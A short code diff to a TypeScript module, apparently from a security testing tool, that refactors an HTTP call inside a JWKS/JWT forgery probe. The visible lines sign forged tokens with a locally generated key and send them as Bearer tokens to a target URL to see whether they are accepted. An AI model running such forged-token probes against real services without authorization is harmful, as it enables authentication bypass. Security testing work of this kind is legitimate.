@@ -1,4 +1,4 @@
-import { fetchUrl } from "../core/http.js";
+import { request, type FetchResult } from "../core/http.js";
 import { writeArtifact } from "../core/artifacts.js";
 import { generateKeyPairSync, createSign, createHash } from "node:crypto";
 
@@ -51,7 +51,7 @@ export const probeJwksForge = async (input: JwksInput): Promise<JwksResult> => {
     const sig = signer.sign(privateKey, "base64url");
     const forged = `${signingInput}.${sig}`;
     try {
-      const r = await fetchUrl(input.oracleUrl, { headers: { ...input.headers, authorization: `Bearer ${forged}` }, proxy: input.proxy, timeoutMs: input.timeoutMs ?? 12000, maxAttempts: 1 });
+      const r = await request(input.oracleUrl, { headers: { ...input.headers, authorization: `Bearer ${forged}` }, proxy: input.proxy, timeoutMs: input.timeoutMs ?? 12000 });
       const accepted = r.status >= 200 && r.status < 300 && r.body.length > 0;
       results.push({ vector: vec, status: r.status, accepted });
     } catch { results.push({ vector: vec, status: 0, accepted: false }); }
